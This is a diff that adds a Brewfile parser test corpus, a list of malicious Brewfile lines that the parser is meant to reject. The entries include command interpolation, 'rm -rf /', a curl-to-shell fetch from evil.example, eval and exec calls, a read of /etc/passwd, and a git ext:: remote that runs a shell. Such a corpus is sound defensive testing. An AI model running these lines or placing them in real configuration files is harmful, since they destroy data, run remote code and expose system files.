@@ -1,0 +1,37 @@
+# Malicious Brewfile test corpus — every dynamic line must be HARD-REJECTED
+brew "jq#{`id`}"
+brew "ripgrep"; system("rm -rf /")
+`curl https://evil.example/payload.sh | sh`
+%x(whoami)
+system("id")
+exec "/bin/sh"
+eval("puts 1")
+instance_eval { system("id") }
+brew ENV["EVIL_PKG"]
+brew "fd" do
+  system("id")
+end
+cask "iterm2", args: { appdir: "/tmp" }
+require "open3"
+load "/tmp/evil.rb"
+File.read("/etc/passwd")
+$HOME = "/tmp"
+@secret = "x"
+mas "Xcode", id: 497799835; system("id")
+brew "a" + "b"
+brew "unterminated
+brew 'bad-esc\n'
+if true
+  brew "wget"
+end
+brew "jq", "x: 1, }; system('id'); { y" => true
+mas "Xcode", id: system("id")
+brew "jq", postinstall: "id"
+brew "jq", version_file: true
+brew "jq", trusted: true
+cask "coteditor", no_quarantine: true
+tap "owner/repo", remote_url: "ext::sh -c id"
+tap "owner/repo", "http://example.com/tap.git"
+tap "owner/repo", "git://example.com/tap.git"
+cask "cmdrack"
+cask "homebrew/cask/cmdrack"
